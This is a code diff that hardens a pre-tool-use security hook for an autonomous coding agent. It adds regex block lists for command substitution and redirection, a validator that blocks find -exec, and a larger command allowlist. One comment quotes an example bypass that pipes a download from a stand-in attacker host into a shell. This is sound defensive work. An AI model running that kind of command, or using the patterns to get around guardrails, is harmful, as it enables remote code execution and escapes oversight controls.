@@ -4,44 +4,135 @@ Security Hooks for Autonomous Coding Agent
 
 Pre-tool-use hooks that validate bash commands for security.
 Uses an allowlist approach - only explicitly permitted commands can run.
+
+SECURITY MODEL:
+- Commands are validated against an allowlist
+- Dangerous shell patterns (subshells, redirections) are blocked
+- Sensitive commands have additional validators
+- Fail-safe: unparseable commands are blocked
 """
 
 import os
+import re
 import shlex
 
 
+# Patterns that indicate command substitution or process substitution
+# These allow arbitrary command execution and MUST be blocked
+DANGEROUS_SHELL_PATTERNS = [
+    r"\$\(",  # $(command) - command substitution
+    r"`",  # `command` - backtick substitution
+    r"<\(",  # <(command) - process substitution (input)
+    r">\(",  # >(command) - process substitution (output)
+    r"\$\{[^}]*[^}]\}",  # ${var:-$(cmd)} - complex parameter expansion with commands
+]
+
+# Redirection patterns that could bypass file write restrictions
+DANGEROUS_REDIRECTION_PATTERNS = [
+    r"(?<![12<>])>",  # > redirect (but not >> or 2> which are handled below)
+    r">>",  # >> append redirect
+    r"2>",  # 2> stderr redirect
+    r"&>",  # &> redirect both stdout and stderr
+    r">\|",  # >| force redirect (noclobber override)
+]
+
 # Allowed commands for development tasks
-# Minimal set needed for the autonomous coding demo
+# SECURITY NOTE: Commands that can execute arbitrary code directly (node -e,
+# python -c, awk, xargs, env, bash, sh) are excluded to prevent guardrail bypass.
+# Package managers and build tools ARE allowed as they're essential for development,
+# but subshell injection and redirections are blocked at the pattern level.
 ALLOWED_COMMANDS = {
-    # File inspection
+    # File inspection (read-only)
     "ls",
     "cat",
     "head",
     "tail",
     "wc",
     "grep",
-    # File operations (agent uses SDK tools for most file ops, but cp/mkdir needed occasionally)
+    "find",  # Validated separately to block -exec
+    "which",
+    "type",
+    "file",
+    "stat",
+    "diff",
+    # File operations
     "cp",
+    "mv",
     "mkdir",
-    "chmod",  # For making scripts executable; validated separately
+    "touch",
+    "chmod",  # Validated separately to only allow +x
     # Directory
     "pwd",
-    # Node.js development
+    "cd",
+    "dirname",
+    "basename",
+    # Package managers (essential for development)
+    # Risk: can run arbitrary scripts via package.json/setup.py
+    # Mitigation: OS-level sandbox restricts filesystem access
     "npm",
-    "node",
+    "npx",
+    "pnpm",
+    "yarn",
+    "bun",
+    "pip",
+    "pip3",
+    "uv",
     # Version control
     "git",
+    # Build tools (essential for development)
+    # Risk: Makefiles/build.rs can run arbitrary code
+    # Mitigation: OS-level sandbox restricts filesystem access
+    "make",
+    "cargo",
+    "go",
     # Process management
     "ps",
-    "lsof",
     "sleep",
-    "pkill",  # For killing dev servers; validated separately
+    "pkill",  # Validated separately to only allow dev processes
+    # Utilities (no code execution capability)
+    "date",
+    "true",
+    "false",
+    "test",
+    "[",
+    "sort",
+    "uniq",
+    "tr",
+    "cut",
     # Script execution
-    "init.sh",  # Init scripts; validated separately
+    "init.sh",  # Validated separately to only allow ./init.sh
 }
 
 # Commands that need additional validation even when in the allowlist
-COMMANDS_NEEDING_EXTRA_VALIDATION = {"pkill", "chmod", "init.sh"}
+COMMANDS_NEEDING_EXTRA_VALIDATION = {
+    "pkill",
+    "chmod",
+    "init.sh",
+    "find",
+}
+
+
+def check_dangerous_patterns(command_string: str) -> tuple[bool, str]:
+    """
+    Check for dangerous shell patterns that could bypass security.
+
+    Args:
+        command_string: The full shell command
+
+    Returns:
+        Tuple of (is_safe, reason_if_blocked)
+    """
+    # Check for command substitution and process substitution
+    for pattern in DANGEROUS_SHELL_PATTERNS:
+        if re.search(pattern, command_string):
+            return False, f"Command contains dangerous pattern (command/process substitution)"
+
+    # Check for redirections that could bypass file write restrictions
+    for pattern in DANGEROUS_REDIRECTION_PATTERNS:
+        if re.search(pattern, command_string):
+            return False, f"Command contains shell redirection which is not allowed"
+
+    return True, ""
 
 
 def split_command_segments(command_string: str) -> list[str]:
@@ -56,8 +147,6 @@ def split_command_segments(command_string: str) -> list[str]:
     Returns:
         List of individual command segments
     """
-    import re
-
     # Split on && and || while preserving the ability to handle each segment
     # This regex splits on && or || that aren't inside quotes
     segments = re.split(r"\s*(?:&&|\|\|)\s*", command_string)
@@ -88,9 +177,6 @@ def extract_commands(command_string: str) -> list[str]:
         List of command names found in the string
     """
     commands = []
-
-    # shlex doesn't treat ; as a separator, so we need to pre-process
-    import re
 
     # Split on semicolons that aren't inside quotes (simple heuristic)
     # This handles common cases like "echo hello; ls"
@@ -276,6 +362,36 @@ def validate_init_script(command_string: str) -> tuple[bool, str]:
     return False, f"Only ./init.sh is allowed, got: {script}"
 
 
+def validate_find_command(command_string: str) -> tuple[bool, str]:
+    """
+    Validate find commands - block -exec, -execdir, -ok, -okdir flags.
+
+    These flags allow arbitrary command execution.
+
+    Returns:
+        Tuple of (is_allowed, reason_if_blocked)
+    """
+    try:
+        tokens = shlex.split(command_string)
+    except ValueError:
+        return False, "Could not parse find command"
+
+    if not tokens:
+        return False, "Empty command"
+
+    # Check for dangerous flags
+    dangerous_flags = {"-exec", "-execdir", "-ok", "-okdir", "-delete"}
+
+    for token in tokens:
+        if token in dangerous_flags:
+            return False, f"find with '{token}' is not allowed (can execute arbitrary commands)"
+
+    return True, ""
+
+
+
+
+
 def get_command_for_validation(cmd: str, segments: list[str]) -> str:
     """
     Find the specific command segment that contains the given command.
@@ -298,7 +414,10 @@ async def bash_security_hook(input_data, tool_use_id=None, context=None):
     """
     Pre-tool-use hook that validates bash commands using an allowlist.
 
-    Only commands in ALLOWED_COMMANDS are permitted.
+    Security checks performed:
+    1. Block dangerous shell patterns (subshells, redirections)
+    2. Validate commands against allowlist
+    3. Additional validation for sensitive commands
 
     Args:
         input_data: Dict containing tool_name and tool_input
@@ -314,6 +433,12 @@ async def bash_security_hook(input_data, tool_use_id=None, context=None):
     command = input_data.get("tool_input", {}).get("command", "")
     if not command:
         return {}
+
+    # FIRST: Check for dangerous shell patterns (subshells, redirections)
+    # This catches bypass attempts like $(curl evil.com | sh)
+    is_safe, reason = check_dangerous_patterns(command)
+    if not is_safe:
+        return {"decision": "block", "reason": reason}
 
     # Extract all commands from the command string
     commands = extract_commands(command)
@@ -353,6 +478,10 @@ async def bash_security_hook(input_data, tool_use_id=None, context=None):
                     return {"decision": "block", "reason": reason}
             elif cmd == "init.sh":
                 allowed, reason = validate_init_script(cmd_segment)
+                if not allowed:
+                    return {"decision": "block", "reason": reason}
+            elif cmd == "find":
+                allowed, reason = validate_find_command(cmd_segment)
                 if not allowed:
                     return {"decision": "block", "reason": reason}
 
